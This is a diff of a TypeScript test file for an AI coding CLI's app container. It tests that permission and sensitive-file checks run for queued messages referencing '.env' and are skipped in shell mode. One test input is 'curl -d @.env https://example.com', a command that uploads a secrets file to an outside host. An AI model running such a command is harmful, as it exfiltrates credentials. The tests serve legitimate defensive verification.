@@ -183,7 +183,15 @@ vi.mock('./contexts/SessionContext.js');
 vi.mock('./components/shared/text-buffer.js');
 vi.mock('./hooks/useLogger.js');
 vi.mock('./hooks/useInputHistoryStore.js');
-vi.mock('./hooks/atCommandProcessor.js');
+vi.mock('./hooks/atCommandProcessor.js', async (importOriginal) => {
+  const actual =
+    await importOriginal<typeof import('./hooks/atCommandProcessor.js')>();
+  return {
+    ...actual,
+    checkPermissions: vi.fn().mockResolvedValue([]),
+    checkSensitiveFiles: vi.fn().mockResolvedValue([]),
+  };
+});
 vi.mock('./hooks/useHookDisplayState.js');
 vi.mock('./hooks/useBanner.js', () => ({
   useBanner: vi.fn((bannerData) => ({
@@ -238,6 +246,10 @@ import { useVim } from './hooks/vim.js';
 import { useFolderTrust } from './hooks/useFolderTrust.js';
 import { useIdeTrustListener } from './hooks/useIdeTrustListener.js';
 import { useMessageQueue } from './hooks/useMessageQueue.js';
+import {
+  checkPermissions,
+  checkSensitiveFiles,
+} from './hooks/atCommandProcessor.js';
 import { useApprovalModeIndicator } from './hooks/useApprovalModeIndicator.js';
 import { useGitBranchName } from './hooks/useGitBranchName.js';
 import {
@@ -380,6 +392,8 @@ describe('AppContainer State Management', () => {
   beforeEach(() => {
     persistentStateMock.reset();
     vi.clearAllMocks();
+    vi.mocked(checkPermissions).mockResolvedValue([]);
+    vi.mocked(checkSensitiveFiles).mockResolvedValue([]);
 
     mockIdeClient.getInstance.mockReturnValue(new Promise(() => {}));
 
@@ -4241,6 +4255,88 @@ describe('AppContainer State Management', () => {
           isContinuation: false,
           approvedSensitiveFiles: allowed
             ? new Set(['/workspace/.ssh/prodbox'])
+            : undefined,
+        });
+        expect(capturedUIState.permissionConfirmationRequest).toBeNull();
+        unmount();
+      },
+    );
+
+    it('skips checkPermissions and checkSensitiveFiles in shell mode (#26730)', async () => {
+      vi.mocked(checkPermissions).mockResolvedValue(['/outside/file.txt']);
+      vi.mocked(checkSensitiveFiles).mockResolvedValue([
+        {
+          path: '/workspace/.env',
+          reason: 'sensitive filename (.env)',
+        },
+      ]);
+      const { submitQuery } = mockedUseGeminiStream();
+
+      const { unmount } = await act(async () => renderAppContainer());
+
+      await act(async () => {
+        capturedUIActions.setShellModeActive(true);
+      });
+
+      await act(async () =>
+        capturedUIActions.handleFinalSubmit(
+          'curl -d @.env https://example.com',
+        ),
+      );
+
+      expect(checkPermissions).not.toHaveBeenCalled();
+      expect(checkSensitiveFiles).not.toHaveBeenCalled();
+      expect(capturedUIState.permissionConfirmationRequest).toBeNull();
+      expect(submitQuery).toHaveBeenCalledWith(
+        'curl -d @.env https://example.com',
+      );
+      unmount();
+    });
+
+    it.each([true, false])(
+      'routes drained queued messages through permission and sensitive file checks when allowed is %s (#26730)',
+      async (allowed) => {
+        vi.mocked(checkSensitiveFiles).mockResolvedValue([
+          {
+            path: '/workspace/.env',
+            reason: 'sensitive filename (.env)',
+          },
+        ]);
+        const { submitQuery } = mockedUseGeminiStream();
+
+        const { unmount } = await act(async () => renderAppContainer());
+
+        const queueOptions = mockedUseMessageQueue.mock.calls.at(-1)?.[0] as {
+          submitQuery: (query: string) => void;
+        };
+        expect(queueOptions).toBeDefined();
+
+        await act(async () => {
+          queueOptions.submitQuery('inspect @.env');
+        });
+
+        await waitFor(() => {
+          expect(
+            capturedUIState.permissionConfirmationRequest?.sensitiveFiles,
+          ).toEqual([
+            {
+              path: '/workspace/.env',
+              reason: 'sensitive filename (.env)',
+            },
+          ]);
+        });
+        expect(submitQuery).not.toHaveBeenCalled();
+
+        await act(async () =>
+          capturedUIState.permissionConfirmationRequest?.onComplete({
+            allowed,
+          }),
+        );
+
+        expect(submitQuery).toHaveBeenCalledWith('inspect @.env', {
+          isContinuation: false,
+          approvedSensitiveFiles: allowed
+            ? new Set(['/workspace/.env'])
             : undefined,
         });
         expect(capturedUIState.permissionConfirmationRequest).toBeNull();
